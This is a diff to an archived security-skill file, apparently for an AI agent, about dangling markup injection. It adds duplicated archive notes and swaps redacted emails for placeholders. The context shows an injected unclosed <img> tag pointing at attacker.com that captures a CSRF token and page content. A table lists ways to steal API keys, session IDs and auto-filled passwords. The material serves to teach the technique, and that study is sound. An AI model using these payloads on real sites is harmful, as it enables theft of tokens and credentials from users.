@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/dangling-markup-injection/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/dangling-markup-injection/SKILL.md on 2026-10-21 -->
+
 ---
 name: dangling-markup-injection
 description: >-
@@ -8,6 +10,9 @@ description: >-
   — exfiltrate CSRF tokens, session data, and page content by injecting unclosed HTML tags
    that capture subsequent page content.
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/dangling-markup-injection`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/dangling-markup-injection/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/dangling-markup-injection`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/dangling-markup-injection/…')`，不要相对 `references/legacy/` 解析。
 
@@ -66,7 +71,7 @@ Page before injection:
   <div>Hello USER_INPUT</div>
   <form>
     <input type="hidden" name="csrf" value="SECRET_TOKEN_123">
-    <input type="text" name="email" value="<EMAIL-REDACTED>">
+    <input type="text" name="email" value="user@target.com">
   </form>
 
 Injected payload:
@@ -76,7 +81,7 @@ Resulting HTML:
   <div>Hello <img src="https://attacker.com/collect?</div>
   <form>
     <input type="hidden" name="csrf" value="SECRET_TOKEN_123">
-    <input type="text" name="email" value="<EMAIL-REDACTED>">
+    <input type="text" name="email" value="user@target.com">
   </form>
   ...rest of page until next matching quote (")...
 ```
@@ -177,7 +182,7 @@ Works in older browsers that support the `background` attribute on table element
 | Target Data | How It Appears in Page | Steal Technique |
 |---|---|---|
 | CSRF token | `<input type="hidden" name="csrf" value="...">` | Dangling `<img src=` before the form |
-| Pre-filled email | `<input value="<EMAIL-REDACTED>">` | Dangling tag before the input |
+| Pre-filled email | `<input value="user@example.com">` | Dangling tag before the input |
 | API keys in page | `var apiKey = "sk-..."` in inline script | Dangling tag before the script block |
 | Session ID in hidden field | `<input name="session" value="...">` | Dangling tag before the form |
 | Auto-filled passwords | Browser auto-fills password field | `<form action=attacker>` with matching input names |
